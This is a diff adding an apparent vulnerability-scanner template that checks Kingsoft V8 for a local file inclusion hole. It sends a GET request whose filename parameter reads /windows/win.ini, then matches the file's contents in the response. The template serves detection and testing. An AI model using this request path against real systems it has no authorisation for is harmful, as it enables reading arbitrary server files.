@@ -1,0 +1,28 @@
+id: kingsoft-v8-file-read
+info:
+  name: Kingsoft 8 - Local File Inclusion
+  severity: high
+  tags:
+  - kingsoft
+  - lfi
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/htmltopdf/downfile.php?filename=/windows/win.ini'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - for 16-bit app support
+    - '[extensions]'
+  - type: word
+    part: header
+    condition: or
+    words:
+    - application/zip
+  - type: status
+    status:
+    - 200
